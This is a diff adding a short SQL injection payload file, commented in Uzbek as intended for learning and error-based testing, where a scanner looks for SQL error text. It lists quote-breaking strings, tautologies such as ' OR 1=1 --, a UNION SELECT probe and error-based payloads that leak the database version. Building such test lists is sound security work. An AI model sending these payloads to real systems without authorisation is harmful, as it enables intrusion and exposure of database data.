@@ -1,0 +1,21 @@
+# SQL Injection xato-chaqiruvchi (error-triggering) payloadlar — o'quv/test maqsadida.
+# error-based tekshiruvда sinaladi (SQL xato matni qidiriladi). # bilan boshlangan qatorlar izoh.
+'
+"
+`
+')
+")
+';
+" ;
+'))
+' OR '
+' OR 1=1 --
+' AND 1=CONVERT(int,(SELECT @@version)) --
+' AND extractvalue(1,concat(0x7e,version())) --
+' AND (SELECT 1 FROM(SELECT COUNT(*),concat(version(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a) --
+%27
+%22
+1'1
+\
+' UNION SELECT NULL --
+) OR ('1'='1
